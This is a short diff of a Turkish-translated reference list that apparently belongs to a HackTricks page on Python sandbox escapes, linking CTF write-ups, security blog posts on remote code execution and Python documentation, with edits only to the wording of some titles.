+- [9] [0xdf: University (HTB) – RCE elde etmek için xhtml2pdf/ReportLab CVE-2023-33733'ten yararlanma](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter – Mirth Connect XStream RCE'si, Mirth karma değerlerinin kırılması ve Flask f-string eval ayrıcalık yükseltmesi](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 Elemeleri: Yazar çözümleri (İngilizce)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Bir LLM RCE'sinin Anatomisi - CyberArk Tehdit Araştırma Blogu](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [BuckeyeCTF 2024 Yazar Çözümleri](https://corgi.rip/posts/buckeye-writeups/)
+- [14] [GeeksforGeeks – Python'da str.format() Güvenlik Açığı](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
+- [15] [ur4ndom – GCTF 2022 Ağaç Kutusu](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
 - [16] [checkoway.net - Düşünceler - Pickle](https://checkoway.net/musings/pickle)
-- [17] [AWS MCP Python Sandbox'ını Kırma](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
-- [18] [PEP 634 - Yapısal Örüntü Eşleştirme: Belirtim](https://peps.python.org/pep-0634/#class-patterns)
+- [17] [AWS MCP Python Korumalı Alanını Aşmak](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [18] [PEP 634 - Yapısal Desen Eşleştirme: Belirtim](https://peps.python.org/pep-0634/#class-patterns)
 - [19] [Python belgeleri - Yerleşik İşlevler: `eval()` ve `str()`](https://docs.python.org/3/library/functions.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
